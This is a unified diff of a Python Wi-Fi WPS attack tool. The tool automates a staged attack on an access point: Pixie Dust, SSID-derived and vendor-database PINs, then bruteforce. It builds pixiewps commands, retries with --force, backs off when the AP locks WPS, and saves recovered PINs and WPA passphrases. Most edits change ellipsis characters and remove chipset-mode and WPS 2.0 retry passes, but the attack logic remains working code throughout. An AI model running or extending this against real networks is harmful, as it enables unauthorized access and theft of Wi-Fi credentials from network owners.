@@ -1447,7 +1447,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
     _freq = getattr(args, '_freq_mhz', 0) or 0
 
     # -- Stage 1: Pixie Dust -----------------------------------------------
-    _stage(1, 'Pixie Dust attack...')
+    _stage(1, 'Pixie Dust attack…')
     logger.debug('Stage 1 -- Pixie Dust attack starting: bssid=%s ssid=%s', bssid, ssid)
     result = companion.single_connection(
         bssid=bssid, ssid=ssid, pixiemode=True,
@@ -1460,7 +1460,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
     # -- Stage 2: SSID-hint PINs ------------------------------------------
     ssid_hints = _ssid_pin_hint(ssid) if ssid else []
     if ssid_hints:
-        _stage(2, f'SSID-hint PINs  ({len(ssid_hints)} candidate(s))...')
+        _stage(2, f'SSID-hint PINs  ({len(ssid_hints)} candidate(s))…')
         for p in ssid_hints:
             result = companion.single_connection(
                 bssid=bssid, ssid=ssid, pin=p, pixiemode=False,
@@ -1487,7 +1487,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
         all_pins = gen.getList(bssid)
     seen      = set(ssid_hints)
     unique    = [p for p in all_pins if p not in seen]
-    _stage(3, f'Vendor algo + DB PINs  ({len(unique)} candidate(s), confidence-ordered)...')
+    _stage(3, f'Vendor algo + DB PINs  ({len(unique)} candidate(s), confidence-ordered)…')
     for p in unique:
         seen.add(p)
         result = companion.single_connection(
@@ -1499,7 +1499,7 @@ def _auto_smart_attack(companion, bssid: str, ssid: str = '', args=None) -> bool
             time.sleep(delay)
 
     # -- Stage 4: Smart bruteforce -----------------------------------------
-    _stage(4, 'Smart bruteforce  (worst-case ~11 000 attempts -- may take hours)...')
+    _stage(4, 'Smart bruteforce  (worst-case ~11 000 attempts -- may take hours)…')
     logger.debug('Stage 4 -- Smart bruteforce starting: bssid=%s', bssid)
     print(f'{warn} WPS rate-limiting by the AP may extend this significantly.')
     companion.smart_bruteforce(bssid, delay=delay)
@@ -1513,7 +1513,7 @@ def isAndroid():
 
 
 def _graceful_sigterm(signum, frame):
-    print(f'\n{warn} Caught signal {signum} -- shutting down cleanly...')
+    print(f'\n{warn} Caught signal {signum} -- shutting down cleanly…')
     raise SystemExit(0)
 
 _signal.signal(_signal.SIGTERM, _graceful_sigterm)
@@ -4192,27 +4192,13 @@ class PixiewpsData:
         return [name for name, val, expected_len in must
                 if not val or len(val) != expected_len]
 
-    def get_pixie_cmd(self, full_range=False, mode=None, wps2_mode=False):
+    def get_pixie_cmd(self, full_range=False, mode=None):
         """Build a pixiewps command string.
 
         Only fields that are present (non-empty) are included in the argument
-        list.  This is critical for partial Pixie Dust attacks: when got_all()
-        is False but partial_ok() is True, fields like pkr / authkey / e_nonce
-        may be empty.  Passing them as empty strings causes pixiewps to fail
-        with an argument-parse error ('invalid hex string' or similar).
-
-        Minimum viable command for a partial attack (partial_ok() = True):
-            pixiewps --pke <PKE> --e-hash1 <H1> --e-hash2 <H2> --force
-
-        Full attack (got_all() = True) adds:
-            --pkr --authkey --e-nonce  (and optionally --r-nonce, --e-s1, --e-s2)
-
-        WPS 2.0 extended fields (r_hash1/2, kdf_key, key_wrap_key, r_snonce1/2)
-        are appended when present -- they are silently ignored by older pixiewps
-        versions that don't support them.
+        list to avoid errors with older versions of pixiewps.
         """
         parts = ['pixiewps']
-        # -- Critical fields (standard attack) ---------------------------
         if self.pke:
             parts += ['--pke',     self.pke]
         if self.pkr:
@@ -4225,38 +4211,10 @@ class PixiewpsData:
             parts += ['--authkey', self.authkey]
         if self.e_nonce:
             parts += ['--e-nonce', self.e_nonce]
-        # -- Standard optional fields -------------------------------------
-        if self.r_nonce:
-            parts += ['--r-nonce', self.r_nonce]
-        if self.e_s1:
-            parts += ['--e-s1',    self.e_s1]
-        if self.e_s2:
-            parts += ['--e-s2',    self.e_s2]
-        if self.e_bssid:
-            parts += ['--e-bssid', self.e_bssid]
-        # -- WPS 2.0 extended fields ---------------------------------------
-        # Only passed when the field is present; older pixiewps versions that
-        # don't accept these flags will simply error-exit, so callers that
-        # need compatibility should gate on got_all_wps2() first.
-        if self.r_hash1:
-            parts += ['--r-hash1', self.r_hash1]
-        if self.r_hash2:
-            parts += ['--r-hash2', self.r_hash2]
-        if self.kdf_key:
-            parts += ['--kdk',     self.kdf_key]
-        if self.key_wrap_key:
-            parts += ['--kwk',     self.key_wrap_key]
-        if self.r_snonce1:
-            parts += ['--r-snonce1', self.r_snonce1]
-        if self.r_snonce2:
-            parts += ['--r-snonce2', self.r_snonce2]
-        # -- Attack modifiers ----------------------------------------------
         if mode is not None:
             parts += ['--mode', str(mode)]
         if full_range:
             parts.append('--force')
-        if wps2_mode:
-            parts.append('--wps-version2')
         return ' '.join(parts)
 
     def summary(self) -> str:
@@ -4525,7 +4483,7 @@ class Companion:
         Clears state, re-creates the config, and re-spawns the process.
         Returns True on success, False if the restart itself fails.
         """
-        print(f'\n{warn} Restarting wpa_supplicant...')
+        print(f'\n{warn} Restarting wpa_supplicant…')
         try:
             if hasattr(self, 'wpas') and self.wpas:
                 try:
@@ -4622,9 +4580,6 @@ class Companion:
                 if self.connection_status.status != 'GOT_PSK':
                     self.connection_status.status = 'WSC_NACK'
                 if pixiemode:
-                    # In Pixie Dust mode the PIN is intentionally a dummy value —
-                    # WSC NACK at M4 is EXPECTED and means we've successfully captured
-                    # the AP's E-Hash1/E-Hash2 crypto material.  This is NOT a failure.
                     print(f'{info} Received WSC NACK (Pixie Dust: crypto data captured — this is normal)')
                 else:
                     print(f'{info} Received WSC NACK')
@@ -4691,20 +4646,20 @@ class Companion:
                 if len(val) == 16 * 2:
                     self.pixie_creds.r_nonce = val
                     if pixiemode:
-                        print(p_status + ' R-Nonce: {}'.format(val))
+                        print(p_status + ' R-Nonce  : {}'.format(val))
             elif ('E-S1' in line and ('hexdump' in line or 'E-S1:' in line)
                   and 'E-S2' not in line):
                 val = get_hex(line)
                 if len(val) == 16 * 2:
                     self.pixie_creds.e_s1 = val
                     if pixiemode:
-                        print(p_status + ' E-S1: {}'.format(val))
+                        print(p_status + ' E-S1     : {}'.format(val))
             elif 'E-S2' in line and ('hexdump' in line or 'E-S2:' in line):
                 val = get_hex(line)
                 if len(val) == 16 * 2:
                     self.pixie_creds.e_s2 = val
                     if pixiemode:
-                        print(p_status + ' E-S2: {}'.format(val))
+                        print(p_status + ' E-S2     : {}'.format(val))
             # -- WPS 2.0 extended fields -----------------------------------
             elif ('R-Hash1' in line or 'RHash1' in line or
                   'Registrar Hash 1' in line or 'r-hash1' in line.lower()):
@@ -4790,7 +4745,7 @@ class Companion:
             self.connection_status.status = 'WPS_FAIL'
             wait = self.connection_status.lock_wait or 60
             self.connection_status.lock_wait = min(wait * 2, 600)
-            print(f'{warn} WPS is locked on this AP! Backing off for {wait}s...')
+            print(f'{warn} WPS is locked on this AP! Backing off for {wait}s…')
             time.sleep(wait)
             self.connection_status.wps_locked = False
         elif ('WPS-FAIL' in line) and (self.connection_status.status != ''):
@@ -4887,8 +4842,7 @@ class Companion:
             might = 'might' in sl and 'vulnerable' in sl
             return r.stdout, might
 
-        # Pass 1 — primary auto-detect run (output shown to user, like reference)
-        cmd = self.pixie_creds.get_pixie_cmd(full_range=full_range)
+        cmd = self.pixie_creds.get_pixie_cmd(full_range)
         if showcmd:
             print(cmd)
         r = subprocess.run(cmd, shell=True, stdout=subprocess.PIPE,
@@ -4898,33 +4852,13 @@ class Companion:
         if pin:
             return pin
 
+        # Detect "might be vulnerable" — AP needs --force (brute-force wider seed range).
+        # Auto-retry once with --force so the user doesn't have to know about this flag.
         stdout_lower = r.stdout.lower()
-        might_vulnerable = 'might' in stdout_lower and 'vulnerable' in stdout_lower
-
-        # Pass 2 — chipset-specific modes (silent, improved logic)
-        _MLABELS = {1: 'Ralink/MediaTek', 2: 'Broadcom', 3: 'Realtek/Ralink-2',
-                    4: 'Atheros/Qualcomm', 5: 'D-Link/Realtek-v2'}
-        chipset_hint = _chipset_mode_hint(self._current_bssid)
-        if chipset_hint:
-            _ordered_modes = (
-                [(chipset_hint, _MLABELS.get(chipset_hint, f'mode-{chipset_hint}'))] +
-                [(m, _MLABELS[m]) for m in (3, 1, 2, 4, 5) if m != chipset_hint]
-            )
-        else:
-            _ordered_modes = [(3, 'Realtek/Ralink-2'), (1, 'Ralink/MediaTek'),
-                              (2, 'Broadcom'), (4, 'Atheros/Qualcomm'), (5, 'D-Link/Realtek-v2')]
-        for mode, _ in _ordered_modes:
-            cmd_m = self.pixie_creds.get_pixie_cmd(full_range=full_range, mode=mode)
-            out, m2 = _run_silent(cmd_m)
-            pin = _extract_pin(out)
-            if pin:
-                return pin
-            might_vulnerable = might_vulnerable or m2
-
-        # Pass 3 — --force retry (reference-style output)
+        might_vulnerable = ('might' in stdout_lower and 'vulnerable' in stdout_lower)
         if might_vulnerable and not full_range:
-            force_cmd = self.pixie_creds.get_pixie_cmd(full_range=True)
             print(f'{warn} AP /might be/ vulnerable — auto-retrying Pixiewps with --force …')
+            force_cmd = self.pixie_creds.get_pixie_cmd(full_range=True)
             print(f'{info} {force_cmd}')
             r2 = subprocess.run(force_cmd, shell=True, stdout=subprocess.PIPE,
                                 stderr=sys.stdout, encoding='utf-8', errors='replace')
@@ -4932,34 +4866,12 @@ class Companion:
             pin = _extract_pin(r2.stdout)
             if pin:
                 return pin
-            # Also try chipset modes silently with --force
-            for mode, _ in _ordered_modes:
-                cmd_f = self.pixie_creds.get_pixie_cmd(full_range=True, mode=mode)
-                out, _ = _run_silent(cmd_f)
-                pin = _extract_pin(out)
-                if pin:
-                    return pin
+            # Still no PIN — give the user the exact command to retry manually with fresh data
             print(f'{warn} Pixiewps could not crack the PIN even with --force.')
             print(f'{info} The AP\'s nonces may have changed. Re-run -K to collect fresh'
                   f' handshake data, then try again.')
             print(f'{info} Manual retry command (paste after fresh data collection):')
             print(f'    {force_cmd}')
-            return False
-
-        # Pass 4 — WPS 2.0 extended attack (silent)
-        _has_ext = (self.pixie_creds.wps2
-                    or bool(self.pixie_creds.r_hash1)
-                    or bool(self.pixie_creds.r_hash2)
-                    or bool(self.pixie_creds.kdf_key)
-                    or bool(self.pixie_creds.key_wrap_key))
-        if _has_ext:
-            for mode_opt, _ in [(None, '')] + _ordered_modes:
-                cmd_w = self.pixie_creds.get_pixie_cmd(
-                    full_range=True, mode=mode_opt, wps2_mode=True)
-                out, _ = _run_silent(cmd_w)
-                pin = _extract_pin(out)
-                if pin:
-                    return pin
 
         return False
 
@@ -5062,8 +4974,7 @@ class Companion:
             sys.stderr.write(f'[FS] FireSoftLogger error (non-fatal): {_fse}\n')
 
     def __saveResult(self, bssid, essid, wps_pin, wpa_psk):
-        if not os.path.exists(self.reports_dir):
-            os.makedirs(self.reports_dir)
+        os.makedirs(self.reports_dir, exist_ok=True)
         filename = os.path.join(self.reports_dir, 'stored')
         dateStr = datetime.now().strftime("%d.%m.%Y %H:%M")
         try:
@@ -5646,7 +5557,7 @@ class Companion:
                     _remaining = int(_lock_end - time.time())
                     if _remaining <= 0:
                         break
-                    sys.stdout.write(f'\r{warn} Resuming in {_remaining:3d}s...  ')
+                    sys.stdout.write(f'\r{warn} Resuming in {_remaining:3d}s…  ')
                     sys.stdout.flush()
                     time.sleep(min(1, _remaining))
                 print()
@@ -6480,10 +6391,10 @@ class RFKill:
                     print(f'{ok} RF-Kill unblocked for WiFi (rfkill tool, attempt {attempt})')
                     return True
                 if attempt == 1:
-                    print(f'{warn} rfkill unblock attempt {attempt} failed, retrying...')
+                    print(f'{warn} rfkill unblock attempt {attempt} failed, retrying…')
                     time.sleep(1)
             except FileNotFoundError:
-                print(f'{warn} rfkill binary not found - trying sysfs fallback...')
+                print(f'{warn} rfkill binary not found - trying sysfs fallback…')
                 if RFKill._sysfs_unblock_wifi():
                     print(f'{ok} RF-Kill unblocked via sysfs')
                     return True
@@ -7854,7 +7765,7 @@ if __name__ == '__main__':
 
     if getattr(args, 'use_nm', False):
         if NetworkManager.is_available():
-            print(f'{info} Disconnecting {args.interface} via NetworkManager...')
+            print(f'{info} Disconnecting {args.interface} via NetworkManager…')
             NetworkManager.disconnect(args.interface)
         else:
             print(f'{warn} nmcli not found -- --use-nm has no effect')
